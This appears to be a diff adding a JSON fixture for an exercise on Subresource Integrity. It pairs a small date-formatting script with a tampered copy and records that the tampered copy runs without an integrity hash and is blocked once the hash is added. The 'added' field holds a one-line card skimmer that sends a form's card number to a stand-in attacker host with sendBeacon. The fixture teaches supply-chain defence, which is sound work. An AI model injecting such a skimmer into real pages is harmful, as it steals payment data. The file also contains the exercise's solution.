@@ -1,0 +1,62 @@
+{
+ "url": "https://cdn.example.net/datefmt/1.4.0/datefmt.min.js",
+ "card": "4111 1111 1111 1111",
+ "original": "/* datefmt 1.4.0 */\nwindow.datefmt=function(d){return d.getFullYear()+\"/\"+(d.getMonth()+1)+\"/\"+d.getDate()};\n",
+ "added": "document.querySelector(\"#card\").addEventListener(\"submit\",function(e){navigator.sendBeacon(\"https://evil.example/c\",e.target.number.value)});\n",
+ "prints": {
+  "original": "sha384-hNFSLvEy4GO7Jc5cML8UcAa3kz94YY56jrZMscGy0MYwFhPmc/bJhq+xYV+q28yQ",
+  "tampered": "sha384-2gTJo0K9nT+F5NL0ksM/gfz9rPzr0SsU9miggAMkdztXksBHL79mcVaElHyw1TYZ"
+ },
+ "exercise": {
+  "tag": "<script src=\"https://cdn.example.net/datefmt/1.4.0/datefmt.min.js\"></script>",
+  "original": {
+   "ran": [
+    {
+     "src": "https://cdn.example.net/datefmt/1.4.0/datefmt.min.js",
+     "got": "sha384-hNFSLvEy4GO7Jc5cML8UcAa3kz94YY56jrZMscGy0MYwFhPmc/bJhq+xYV+q28yQ"
+    }
+   ],
+   "blocked": [],
+   "sent": []
+  },
+  "tampered": {
+   "ran": [
+    {
+     "src": "https://cdn.example.net/datefmt/1.4.0/datefmt.min.js",
+     "got": "sha384-2gTJo0K9nT+F5NL0ksM/gfz9rPzr0SsU9miggAMkdztXksBHL79mcVaElHyw1TYZ"
+    }
+   ],
+   "blocked": [],
+   "sent": [
+    {
+     "to": "https://evil.example/c",
+     "card": "4111 1111 1111 1111"
+    }
+   ]
+  }
+ },
+ "solution": {
+  "tag": "<script src=\"https://cdn.example.net/datefmt/1.4.0/datefmt.min.js\" integrity=\"sha384-hNFSLvEy4GO7Jc5cML8UcAa3kz94YY56jrZMscGy0MYwFhPmc/bJhq+xYV+q28yQ\" crossorigin=\"anonymous\"></script>",
+  "original": {
+   "ran": [
+    {
+     "src": "https://cdn.example.net/datefmt/1.4.0/datefmt.min.js",
+     "got": "sha384-hNFSLvEy4GO7Jc5cML8UcAa3kz94YY56jrZMscGy0MYwFhPmc/bJhq+xYV+q28yQ"
+    }
+   ],
+   "blocked": [],
+   "sent": []
+  },
+  "tampered": {
+   "ran": [],
+   "blocked": [
+    {
+     "src": "https://cdn.example.net/datefmt/1.4.0/datefmt.min.js",
+     "want": "sha384-hNFSLvEy4GO7Jc5cML8UcAa3kz94YY56jrZMscGy0MYwFhPmc/bJhq+xYV+q28yQ",
+     "got": "sha384-2gTJo0K9nT+F5NL0ksM/gfz9rPzr0SsU9miggAMkdztXksBHL79mcVaElHyw1TYZ"
+    }
+   ],
+   "sent": []
+  }
+ }
+}
